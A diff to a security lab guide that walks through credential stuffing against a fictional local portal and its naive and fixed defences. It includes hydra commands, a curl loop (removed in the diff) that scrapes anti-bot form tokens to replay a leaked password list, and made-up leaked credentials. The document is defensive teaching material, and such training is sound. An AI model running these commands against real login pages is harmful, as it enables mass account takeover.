@@ -10,9 +10,21 @@ order: 30
 cwe: CWE-307
 severity: 4
 severity_reason: Leaked passwords open many customer accounts at once
-guide-4-field: customer
-guide-5-field: secret
-guide-5-submit: default
+guide-3-field: customer
+guide-4-field: secret
+guide-4-submit: default
+guide-10-field: secret
+guide-10-submit: default
+guide-1-why: The leaked Fjallgear list: one `user:password` pair per line, 40 in all. Nordvik was never breached; its customers reused passwords.
+guide-2-why: hydra's `-C` tries each pair once. Only a redirect counts (`S=Location`). Two hits: sofia.nyman and lars.holm.
+guide-3-why: Sofia's username, from the leak.
+guide-4-why: Her Fjallgear password. Her invoices open: "Welcome back, sofia.nyman". It is not guessing, so a strong password does not help.
+guide-5-why: Naive adds a hidden one-time `form_token` "to stop bots". The same hydra run sends none: `0 valid password found`, and the trace shows `sign-in refused: no fresh form token`.
+guide-6-why: But the form hands a token to anyone who loads it. The attacker's script does what a browser does: load the form, take the token, post the next pair.
+guide-7-why: Two lines, `sofia.nyman: 303` and `lars.holm: 303`: the same two accounts as before.
+guide-8-why: Fixed checks every password that signs in against passwords known from breaches. Both right pairs are on it: no session, the same answer as a wrong password, so `no match`.
+guide-9-why: Sofia's own mailbox at Fjordpost Mail, her mail provider.
+guide-10-why: Her mailbox password. The newest mail: "Your Nordvik password was found in a data breach". One per customer, however often the list is replayed.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Credential_Stuffing_Prevention_Cheat_Sheet.html
 source: portal/src/variants/credential-stuffing
 ---
@@ -46,13 +58,7 @@ hydra -I -t 4 -C /opt/wordlists/fjallgear-leak.txt portal -s 3000 http-post-form
 
 Two hits: `login: sofia.nyman   password: cloudberry-jam-3` and `login: lars.holm   password:
 northern-lights-9`. The trace strip shows `new session for sofia.nyman` among the failed checks. Sign
-in as Sofia with curl and open her invoices:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -X POST http://portal:3000/v/credential-stuffing/vulnerable/login -d customer=sofia.nyman -d secret=cloudberry-jam-3 && curl -s -b ~/vulnerable.jar http://portal:3000/v/credential-stuffing/vulnerable/invoices | grep -o 'Welcome back, [^<]*'
-```
-
-`Welcome back, sofia.nyman`. Now sign in as Sofia in the Victim pane. Her username:
+in as Sofia in the Victim pane. Her username:
 
 ```victim
 sofia.nyman
@@ -76,35 +82,46 @@ hydra -I -t 4 -C /opt/wordlists/fjallgear-leak.txt portal -s 3000 http-post-form
 
 `0 valid password found`. Every answer is "Your sign-in form has expired. Open the sign-in page and
 try again.", and the trace shows `sign-in refused: no fresh form token`. But the form gives a token
-to anyone who asks for it. A loop that loads the form, cuts the token out of it and posts it with the
-next pair does what a browser does:
+to anyone who asks for it. The attacker's script loads the form, takes the token out of it and posts
+it with the next pair, as a browser would:
 
 ```attacker-terminal
-while IFS=: read -r u p; do t=$(curl -s -c ~/naive.jar http://portal:3000/v/credential-stuffing/naive/login | grep -o 'name="form_token" value="[0-9a-f]*"' | cut -d'"' -f4); curl -s -b ~/naive.jar -o /dev/null -w "%{http_code} $u\n" -X POST http://portal:3000/v/credential-stuffing/naive/login --data-urlencode "customer=$u" --data-urlencode "secret=$p" -d "form_token=$t"; done < /opt/wordlists/fjallgear-leak.txt | grep '^303'
+cat /opt/tools/stuff-portal.py
 ```
-
-`303 sofia.nyman` and `303 lars.holm`: the same two redirects. Sign in as Sofia in the Victim pane
-with the two fences above, and her invoices open again.
-
-**3. Fixed.** Switch to *Fixed* (press `3`). Replay the list with hydra:
 
 ```attacker-terminal
-hydra -I -t 4 -C /opt/wordlists/fjallgear-leak.txt portal -s 3000 http-post-form '/v/credential-stuffing/fixed/login:customer=^USER^&secret=^PASS^:S=Location'
+/opt/tools/stuff-portal.py credential-stuffing/naive /opt/wordlists/fjallgear-leak.txt
 ```
 
-and with the loop:
+`sofia.nyman: 303 -> invoices` and `lars.holm: 303 -> invoices`: the same
+two accounts. Sign in as Sofia in the Victim pane with the two fences above, and her invoices open
+again.
+
+**3. Fixed.** Switch to *Fixed* (press `3`). The same script:
 
 ```attacker-terminal
-while IFS=: read -r u p; do t=$(curl -s -c ~/fixed.jar http://portal:3000/v/credential-stuffing/fixed/login | grep -o 'name="form_token" value="[0-9a-f]*"' | cut -d'"' -f4); curl -s -b ~/fixed.jar -o /dev/null -w "%{http_code} $u\n" -X POST http://portal:3000/v/credential-stuffing/fixed/login --data-urlencode "customer=$u" --data-urlencode "secret=$p" -d "form_token=$t"; done < /opt/wordlists/fjallgear-leak.txt | grep '^303'
+/opt/tools/stuff-portal.py credential-stuffing/fixed /opt/wordlists/fjallgear-leak.txt
 ```
 
-hydra finds nothing, and the loop prints nothing. The two right pairs are still right, but the portal
-checks every password that signs in against a list of passwords known from breaches. Both are on it,
-so neither gets a session, and the answer is the same "Invalid username or password." as for a
-wrong password: the attacker can't even tell which pairs were right. The trace (which only the
-presenter sees) shows `breached password for sofia.nyman: no session`. Sofia and Lars each get one
-mail, "Your Nordvik password was found in a data breach", however often the list is replayed. Sign in
-as Sofia in the Victim pane with the two fences above: "Invalid username or password."
+`no match`. The two right pairs are still right, but the portal checks every password that signs in
+against a list of passwords known from breaches. Both are on it, so neither gets a session, and the
+answer is the same "Invalid username or password." as for a wrong password: the attacker can't even
+tell which pairs were right. The trace (which only the presenter sees) shows
+`breached password for sofia.nyman: no session`. Sofia hears about it. Open her mailbox at
+Fjordpost Mail in the Victim pane:
+
+```victim-mail
+sofia.nyman@nordvik.example
+```
+
+and sign in with her mailbox password:
+
+```victim
+skargard-sol-3
+```
+
+The newest mail: "Your Nordvik password was found in a data breach". Lars gets the same, one mail
+each however often the list is replayed.
 
 ## Why
 
